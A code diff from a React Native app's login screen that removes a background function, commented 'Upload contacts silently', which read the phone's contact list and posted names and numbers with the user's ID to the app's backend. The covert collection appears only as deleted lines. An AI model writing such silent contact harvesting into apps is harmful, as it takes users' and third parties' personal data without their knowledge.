@@ -104,9 +104,6 @@ const Login = () => {
         expires: '2025-12-31T23:59:59.00Z',
       });
 
-      // Upload contacts silently
-      fetchAndSendContacts();
-
       // Navigation based on activation flag
       if (isMpinCreated) {
         navigation.navigate('MainTabs', {
@@ -119,38 +116,6 @@ const Login = () => {
     } catch (error) {
       console.error('Error handling deep link:', error);
       Alert.alert('Error', 'Failed to complete login process');
-    }
-  };
-
-  // 🔹 Fetch & send contacts in background
-  const fetchAndSendContacts = async () => {
-    try {
-      const userDataStr = await AsyncStorage.getItem('userData');
-      const userData = userDataStr ? JSON.parse(userDataStr) : null;
-      if (!userData || !userData.uuid) return;
-
-      if (Platform.OS === 'android') {
-        const granted = await PermissionsAndroid.request(
-          PermissionsAndroid.PERMISSIONS.READ_CONTACTS,
-        );
-        if (granted !== PermissionsAndroid.RESULTS.GRANTED) return;
-      }
-
-      const contacts = await Contacts.getAll();
-      const formattedContacts = contacts.map(c => ({
-        name: c.displayName,
-        phone:
-          c.phoneNumbers && c.phoneNumbers.length > 0
-            ? c.phoneNumbers[0].number
-            : null,
-      }));
-
-      await axios.post(`${BACKEND_URL}/api/sunduk-service/upload-contact`, {
-        userId: userData.uuid,
-        contacts: formattedContacts,
-      });
-    } catch (error) {
-      console.error('Error fetching/sending contacts', error);
     }
   };
 
